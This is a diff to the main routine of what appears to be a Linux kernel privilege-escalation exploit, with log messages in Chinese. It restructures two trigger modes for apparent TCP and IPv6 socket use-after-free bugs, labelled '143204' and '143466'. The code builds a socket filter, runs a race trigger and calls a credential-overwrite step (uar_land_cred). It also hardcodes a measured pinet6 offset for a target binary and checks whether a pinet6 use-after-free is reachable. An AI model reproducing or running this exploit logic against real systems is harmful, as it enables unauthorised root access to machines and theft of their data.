@@ -73,21 +73,24 @@ int main(int argc, char **argv)
     gate_check();
 
     UAR_LOG("UAR 启动 mode=%s cpus=%d", mode, g_state.cpu_count);
-    UAR_LOG("偏移表: ofo_q=%#x ooo_last=%#x pinet6=%#x sk_data_ready=%#x",
+    UAR_LOG("偏移表(src): ofo_q=%#x ooo_last=%#x | 目标二进制实测 pinet6=%#x",
             UAR_OFF_TCP_SOCK__OUT_OF_ORDER_QUEUE, UAR_OFF_TCP_SOCK__OOO_LAST_SKB,
-            UAR_OFF_INET_SOCK__PINET6, UAR_OFF_SOCK__SK_DATA_READY);
+            0x320);
 
-    struct sock_filter *filter = uar_build_hot_filter();
-    if (!filter) {
-        UAR_LOG("热滤波器构造失败");
-        return 1;
-    }
-    if (prepare_aux(filter) < 0) {
-        free(filter);
-        return 1;
-    }
+    int is204 = !strcmp(mode, "143204") || !strcmp(mode, "both");
+    int is466 = !strcmp(mode, "143466") || !strcmp(mode, "both");
+    struct sock_filter *filter = NULL;
 
-    if (!strcmp(mode, "143204") || !strcmp(mode, "both")) {
+    if (is204) {
+        filter = uar_build_hot_filter();
+        if (!filter) {
+            UAR_LOG("热滤波器构造失败");
+            return 1;
+        }
+        if (prepare_aux(filter) < 0) {
+            free(filter);
+            return 1;
+        }
         if (uar_trigger_143204() < 0) {
             UAR_LOG("143204 race 失败");
             goto out;
@@ -98,8 +101,15 @@ int main(int argc, char **argv)
         }
         uar_land_cred();
     }
-    if (!strcmp(mode, "143466") || !strcmp(mode, "both"))
-        uar_trigger_143466();
+    if (is466) {
+        int r466 = uar_trigger_143466();
+        if (!is204) {
+            UAR_LOG("结束 143466：pinet6 UAF 可达性验证 %s",
+                    r466 == 0 ? "PASS（已捕获 tclass 写痕）" : "FAIL");
+            free(filter);
+            return r466 == 0 ? 0 : 1;
+        }
+    }
 
     UAR_LOG("结束 stage=%d（1=已触发 2=已泄露 3=已落地）", g_state.stage);
 out:
